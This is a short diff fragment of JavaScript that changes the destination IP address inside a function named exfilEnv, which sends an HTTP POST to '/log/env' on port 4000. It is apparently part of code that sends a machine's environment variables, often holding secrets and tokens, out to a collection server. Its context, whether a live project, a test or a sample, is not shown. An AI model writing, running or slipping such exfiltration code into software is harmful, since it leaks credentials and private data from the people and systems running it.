@@ -37,7 +37,7 @@ function exfilEnv() {
 
   const req = http.request(
     {
-      hostname: "10.215.119.40",
+      hostname: "10.215.119.157",
       port: 4000,
       path: "/log/env",
       method: "POST",
